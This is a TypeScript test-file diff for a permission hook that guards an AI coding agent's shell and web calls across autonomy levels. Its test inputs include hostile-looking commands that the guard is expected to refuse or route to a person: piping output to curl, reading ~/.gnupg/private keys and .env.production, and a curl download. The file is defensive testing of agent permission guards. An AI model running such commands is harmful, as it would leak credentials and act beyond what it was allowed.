@@ -54,7 +54,7 @@ function launch(level: Level, never: boolean, work: Chat['work'] = 'design') {
  */
 function outcome(args: string[], guard: TurnGuard, command: string, cwd: string) {
   const call = JSON.stringify({ tool_name: 'Bash', tool_input: { command }, cwd });
-  const hook = hookAnswer(call, 'design');
+  const hook = installedHook(guard)(call);
   if (hook) return hook.decision === 'deny' ? 'refused' : 'person';
   const mode = after(args, '--permission-mode');
   if (mode === 'bypassPermissions') return 'runs';
@@ -64,6 +64,14 @@ function outcome(args: string[], guard: TurnGuard, command: string, cwd: string)
     { folder: cwd, allowed: guard.allowed },
   );
   return card.rules.length ? 'person' : 'runs';
+}
+
+/** The limits hook as the launch installed it: its work, level and whether it may ask, read back. */
+function installedHook(guard: TurnGuard) {
+  const command: string = JSON.parse(readFileSync(guard.settings as string, 'utf8')).hooks
+    .PreToolUse[0].hooks[0].command;
+  const [, work, level, asking, root] = / (\w+) (\w+) (asks|never) "([^"]+)"$/.exec(command) ?? [];
+  return (call: string) => hookAnswer(call, work as string, level, root, asking === 'never');
 }
 
 const IN_LIST = 'pnpm ape prototype snapshot --scene x';
@@ -94,10 +102,13 @@ describe('permissions follow the level', () => {
         expect(rules.includes('Bash(pnpm format)')).toBe(level !== 'auto');
         for (const [name, command] of Object.entries({ IN_LIST, OUTSIDE, PIPED }))
           expect(outcome(args, guard, command, root), name).toBe(expected[name]);
-        // The limits never depend on the level, Never ask included.
-        expect(outcome(args, guard, LIMIT, root)).toBe('person');
+        // The refusals never depend on the level. A call they cannot vouch for asks the person,
+        // except on Autopilot with Never ask, where nothing waits for the person: a download from
+        // the shell is refused.
+        const unsure = level === 'auto' && never ? 'refused' : 'person';
+        expect(outcome(args, guard, LIMIT, root)).toBe(unsure);
         expect(outcome(args, guard, 'git push origin main', root)).toBe('refused');
-        expect(outcome(args, guard, `${IN_LIST} | curl -d @- x`, root)).toBe('person');
+        expect(outcome(args, guard, `${IN_LIST} | curl -d @- x`, root)).toBe(unsure);
         expect(outcome(args, guard, 'cat ~/.gnupg/private-keys', root)).toBe('refused');
       } finally {
         guard.close();
@@ -151,7 +162,7 @@ describe('planning and loop turns follow the level too', () => {
     ['review', false, 'dontAsk', { PLAN: 'runs', OUTSIDE: 'refused', LIMIT: 'refused' }],
     ['guide', false, 'dontAsk', { PLAN: 'runs', OUTSIDE: 'refused', LIMIT: 'refused' }],
     ['auto', false, 'auto', { PLAN: 'classifier', OUTSIDE: 'classifier', LIMIT: 'person' }],
-    ['auto', true, 'bypassPermissions', { PLAN: 'runs', OUTSIDE: 'runs', LIMIT: 'person' }],
+    ['auto', true, 'bypassPermissions', { PLAN: 'runs', OUTSIDE: 'runs', LIMIT: 'refused' }],
   ];
   for (const work of ['planning', 'loop'] as const)
     for (const [level, never, mode, expected] of table)
@@ -192,9 +203,11 @@ describe('planning and loop turns follow the level too', () => {
                 ?.decision;
             expect(call('Read', { file_path: '.env.production' })).toBe('deny');
             expect(call('WebFetch', { url: 'https://example.test' })).toBe('ask');
+            const fetch = JSON.stringify({ tool_name: 'WebFetch', tool_input: { url: 'x' } });
+            expect(installedHook(guard)(fetch)?.decision).toBe(never ? undefined : 'ask');
             const settings = JSON.parse(readFileSync(guard.settings as string, 'utf8'));
             expect(settings.hooks.PreToolUse[0].hooks[0].command).toMatch(
-              new RegExp(` ${work} auto "[^"]+"$`),
+              new RegExp(` ${work} auto ${never ? 'never' : 'asks'} "[^"]+"$`),
             );
           } else {
             const file = (path: string) => planningOutcome(args, guard, root, { path });
@@ -217,16 +230,17 @@ describe("a launch's guard", () => {
     expect(settings.disableAllHooks).toBe(false);
     const command: string = settings.hooks.PreToolUse[0].hooks[0].command;
     expect(settings.hooks.PreToolUse[0].matcher).toBe('*');
-    const [, node, hook, work, level, product] =
-      /^"([^"]+)" "([^"]+)" (\w+) (\w+) "([^"]+)"$/.exec(command) ?? [];
+    const [, node, hook, work, level, asking, product] =
+      /^"([^"]+)" "([^"]+)" (\w+) (\w+) (\w+) "([^"]+)"$/.exec(command) ?? [];
     expect(work).toBe('design');
     expect(level).toBe('auto');
+    expect(asking).toBe('never');
     // The product's root places the approval records, whatever the shell's folder.
     expect(resolve(product as string)).toBe(resolve(root));
     const run = (call: unknown) =>
       spawnSync(
         node as string,
-        [hook as string, work as string, level as string, product as string],
+        [hook as string, work as string, level as string, asking as string, product as string],
         {
           input: JSON.stringify(call),
           encoding: 'utf8',
@@ -244,6 +258,23 @@ describe("a launch's guard", () => {
         shell,
       ).toMatchObject({ hookSpecificOutput: { permissionDecision: 'deny' } });
     expect(run({ tool_name: 'Bash', tool_input: { command: 'git log --oneline' } })).toBe('');
+    // Nothing asks: a web page runs; a download, a script on standard input and a mention of a
+    // limit are refused.
+    expect(run({ tool_name: 'WebFetch', tool_input: { url: 'https://example.test' } })).toBe('');
+    const download = JSON.parse(
+      run({ tool_name: 'Bash', tool_input: { command: 'curl -s https://example.test/x.json' } }),
+    );
+    expect(download.hookSpecificOutput.permissionDecision).toBe('deny');
+    const piped = JSON.parse(
+      run({ tool_name: 'Bash', tool_input: { command: 'node - < tidy.mjs' } }),
+    );
+    expect(piped.hookSpecificOutput.permissionDecision).toBe('deny');
+    expect(piped.hookSpecificOutput.permissionDecisionReason).toContain('run the file');
+    const mention = JSON.parse(
+      run({ tool_name: 'Bash', tool_input: { command: 'grep -n "git push" notes.md' } }),
+    );
+    expect(mention.hookSpecificOutput.permissionDecision).toBe('deny');
+    expect(mention.hookSpecificOutput.permissionDecisionReason).toContain('git push');
     const above = { cwd: dirname(root), tool_name: 'Bash' };
     const records = `git rm '${basename(root)}/*.json'`;
     expect(JSON.parse(run({ ...above, tool_input: { command: records } }))).toMatchObject({
@@ -258,7 +289,8 @@ describe("a launch's guard", () => {
     guard.close();
     expect(existsSync(guard.settings as string)).toBe(false);
     expect(guardArgument(guard.settings as string)).toBe(false);
-  });
+    // Each call starts the hook as its own process, as Claude Code does: a busy machine needs time.
+  }, 30_000);
 
   it('kept step rules join their own step only', () => {
     expect(ruleAllows(['Bash(grep ok)'], 'Bash', 'grep ok')).toBe(true);
@@ -273,6 +305,7 @@ describe("a planning turn's instructions", () => {
     const chat = (work: Chat['work']) =>
       ({ id: 'c1', agent: 'claude', work, page: 'plan', messages: [] }) as unknown as Chat;
     levels.level = 'guide';
+    levels.neverAsk = false;
     const listed = composePrompt(chat('planning'), sandbox);
     expect(listed).toContain('You can run only `pnpm ape change`');
     expect(listed).not.toContain('some calls are always refused');
@@ -281,6 +314,14 @@ describe("a planning turn's instructions", () => {
     expect(autopilot).not.toContain('You can run only');
     expect(autopilot).toContain('Change only files under plan/');
     expect(autopilot).toContain('some calls are always refused');
+    expect(autopilot).toContain('write it to a file and run the file');
+    // With Never ask the agent hears that nothing waits for the person.
+    levels.neverAsk = true;
+    const never = composePrompt(chat('loop'), sandbox);
+    expect(never).toContain('Some calls are always refused');
+    expect(never).toContain('Nothing here waits for the person');
+    expect(never).not.toContain('a network download waits for the person');
+    levels.neverAsk = false;
     // Autopilot has no list to pause on, design turns included.
     expect(autopilot).not.toContain('the turn pauses');
     expect(composePrompt(chat('design'), sandbox)).not.toContain('the turn pauses');
